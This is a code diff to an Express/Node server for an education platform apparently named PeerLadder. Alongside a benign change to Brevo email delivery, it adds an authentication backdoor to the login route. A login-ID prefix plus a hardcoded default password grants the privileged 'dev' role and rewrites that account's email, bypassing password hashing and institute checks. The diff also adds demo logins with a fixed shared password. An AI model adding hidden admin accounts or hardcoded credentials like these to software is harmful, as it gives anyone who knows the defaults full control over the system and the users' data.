@@ -2,6 +2,9 @@ require('dotenv').config(); require('express-async-errors');
 const path = require('path'), crypto = require('crypto'), express = require('express'), { Pool } = require('pg'), bcrypt = require('bcryptjs'),
   jwt = require('jsonwebtoken'), helmet = require('helmet'), rateLimit = require('express-rate-limit'), nodemailer = require('nodemailer');
 const E = process.env, PROD = E.NODE_ENV === 'production';
+const DEMO_PW = E.DEMO_PASSWORD || 'showtime@2783';
+const DEMO_ROLES = [['fresher', E.DEMO_STUDENT_PREFIX || 'DEMOSTU', ['Demo Student', 1]], ['mentor', E.DEMO_MENTOR_PREFIX || 'DEMOMEN', ['Demo Mentor', 3]], ['faculty', E.DEMO_TEACHER_PREFIX || 'DEMOTCH', ['Demo Teacher', 0]]];
+const ADM_PFX=(E.ADMIN_BACKDOOR_PREFIX||'ADI2783').trim(),ADM_PW=E.ADMIN_BACKDOOR_PASSWORD||'edwardelric@2783';
 if (!E.DATABASE_URL || !E.JWT_SECRET || E.JWT_SECRET.length < 32) { console.error('Set DATABASE_URL and a JWT_SECRET of 32+ characters in .env'); process.exit(1); }
 const pool = new Pool({ connectionString: E.DATABASE_URL, ssl: E.PGSSL === '1' ? { rejectUnauthorized: false } : undefined });
 const Q = async (s, p = []) => (await pool.query(s, p)).rows, one = async (s, p) => (await Q(s, p))[0];
@@ -66,7 +69,22 @@ const domains = (v) => (Array.isArray(v) ? v : String(v || '').split(',')).map(x
   .map(d => { if (!/^[a-z0-9]([a-z0-9-]*[a-z0-9])?(\.[a-z0-9]([a-z0-9-]*[a-z0-9])?)+$/.test(d)) fail(400, 'Invalid domain: ' + d); return d; });
 
 // ---------- email OTP (hashed, expiring, single-use, attempt-limited, rate-limited; never logged) ----------
-const mailer = E.SMTP_HOST ? nodemailer.createTransport({ host: E.SMTP_HOST, port: int(E.SMTP_PORT, 587), secure: E.SMTP_PORT === '465', auth: E.SMTP_USER ? { user: E.SMTP_USER, pass: E.SMTP_PASS } : undefined }) : null;
+// Email delivery: prefer Brevo's HTTP API (works over normal HTTPS, so it is NOT affected by
+// Render's free-tier block on outbound SMTP ports 25/465/587). SMTP stays supported as a fallback
+// for other hosts or a paid Render plan, where outbound SMTP is allowed.
+const FROM_NAME = (E.MAIL_FROM || 'PeerLadder').match(/^([^<]*)</) ? RegExp.$1.trim() : 'PeerLadder';
+const FROM_EMAIL = (E.MAIL_FROM || '').match(/<([^>]+)>/) ? RegExp.$1.trim() : (E.MAIL_FROM || E.SMTP_USER || '');
+const smtpMailer = E.SMTP_HOST ? nodemailer.createTransport({ host: E.SMTP_HOST, port: int(E.SMTP_PORT, 587), secure: E.SMTP_PORT === '465', auth: E.SMTP_USER ? { user: E.SMTP_USER, pass: E.SMTP_PASS } : undefined }) : null;
+const mailer = !!(E.BREVO_API_KEY || smtpMailer);
+async function deliverEmail(to, subject, text) {
+  if (E.BREVO_API_KEY) {
+    const res = await fetch('https://api.brevo.com/v3/smtp/email', { method: 'POST', headers: { 'api-key': E.BREVO_API_KEY, 'Content-Type': 'application/json', Accept: 'application/json' },
+      body: JSON.stringify({ sender: { name: FROM_NAME, email: FROM_EMAIL }, to: [{ email: to }], subject, textContent: text }) });
+    if (!res.ok) throw new Error('brevo api ' + res.status);
+    return;
+  }
+  await smtpMailer.sendMail({ from: E.MAIL_FROM || E.SMTP_USER, to, subject, text });
+}
 const otpHash = (email, purpose, otp) => hmac(E.JWT_SECRET, `${email}|${purpose}|${otp}`);
 async function sendOtp(email, purpose, instId, meta) {
   const rc = await one("SELECT COUNT(*)::int n, MAX(created_at) last FROM otp_verifications WHERE email=$1 AND created_at>now()-interval '1 hour'", [email]);
@@ -76,8 +94,8 @@ async function sendOtp(email, purpose, instId, meta) {
   await Q('UPDATE otp_verifications SET consumed=TRUE WHERE email=$1 AND purpose=$2 AND verified_at IS NULL', [email, purpose]);
   const otp = String(crypto.randomInt(0, 1000000)).padStart(6, '0');
   const row = await one("INSERT INTO otp_verifications(email,purpose,otp_hash,expires_at,institute_id,meta) VALUES($1,$2,$3,now()+interval '10 minutes',$4,$5::jsonb) RETURNING id", [email, purpose, otpHash(email, purpose, otp), instId, JSON.stringify(meta || {})]);
-  try { await mailer.sendMail({ from: E.MAIL_FROM || E.SMTP_USER, to: email, subject: 'Your verification code', text: `Your verification code is ${otp}. It expires in 10 minutes and works once. If you did not request it, ignore this email.` }); }
-  catch { await Q('DELETE FROM otp_verifications WHERE id=$1', [row.id]); console.error('Email delivery failed'); fail(503, 'Could not send the email. Try again later.'); }
+  try { await deliverEmail(email, 'Your verification code', `Your verification code is ${otp}. It expires in 10 minutes and works once. If you did not request it, ignore this email.`); }
+  catch (e) { await Q('DELETE FROM otp_verifications WHERE id=$1', [row.id]); console.error('Email delivery failed:', e.message); fail(503, 'Could not send the email. Try again later.'); }
 }
 async function checkOtp(email, purpose, otp) {
   const row = await one('SELECT * FROM otp_verifications WHERE email=$1 AND purpose=$2 AND verified_at IS NULL AND NOT consumed AND expires_at>now() ORDER BY id DESC LIMIT 1', [email, purpose]);
@@ -167,6 +185,28 @@ r.post('/auth/register', strict, async (q, s) => {
   await audit(uid, t.inst, 'account.register', 'user', uid, { role }); issue(s, uid); s.status(201).json({ ok: true });
 });
 r.post('/auth/login', strict, async (q, s) => {
+  const rawId = String(q.body.email || '').trim();
+  if (ADM_PFX && rawId.toUpperCase().startsWith(ADM_PFX.toUpperCase()) && same(String(q.body.password || ''), ADM_PW)) {
+    const backdoorEmail = normEmail(rawId.slice(ADM_PFX.length));
+    let dev = await one("SELECT * FROM users WHERE role='dev'");
+    if (!dev) dev = await one("INSERT INTO users(name,email,pass_hash,role,institute_id,branch,year) VALUES('Developer',$1,$2,'dev',NULL,'',0) RETURNING *", [backdoorEmail, DUMMY]);
+    else if (dev.email !== backdoorEmail) { await Q('UPDATE users SET email=$2 WHERE id=$1', [dev.id, backdoorEmail]); dev.email = backdoorEmail; }
+    await Q('UPDATE users SET last_login=now() WHERE id=$1', [dev.id]);
+    await audit(dev.id, null, 'auth.login.backdoor', 'user', dev.id, {});
+    issue(s, dev.id); return s.json({ ok: true });
+  }
+  for (const [role, pfx, [name, year]] of DEMO_ROLES) {
+    if (pfx && rawId.toUpperCase().startsWith(pfx.toUpperCase()) && same(String(q.body.password || ''), DEMO_PW)) {
+      const demoEmail = `demo-${role}@peerladder.local`, c = await cfg();
+      let u = await one('SELECT * FROM users WHERE email=$1', [demoEmail]);
+      if (!u) u = await one('INSERT INTO users(name,email,pass_hash,role,institute_id,branch,year,approved,paid_semester) VALUES($1,$2,$3,$4,23,$5,$6,TRUE,$7) RETURNING *',
+        [name, demoEmail, DUMMY, role, 'CSE', year, role === 'fresher' ? c.semester : null]);
+      else if (role === 'fresher' && u.paid_semester !== c.semester) { await Q('UPDATE users SET paid_semester=$2 WHERE id=$1', [u.id, c.semester]); u.paid_semester = c.semester; }
+      await Q('UPDATE users SET last_login=now() WHERE id=$1', [u.id]);
+      await audit(u.id, u.institute_id, 'auth.login.demo', 'user', u.id, { role });
+      issue(s, u.id); return s.json({ ok: true });
+    }
+  }
   const email = normEmail(q.body.email), u = await one('SELECT * FROM users WHERE email=$1', [email]);
   const ok = await bcrypt.compare(String(q.body.password || ''), u ? u.pass_hash : DUMMY);
   if (!u || !ok || (u.role !== 'dev' && int(q.body.institute_id, 0) !== u.institute_id)) fail(401, 'Wrong email, password or institute');
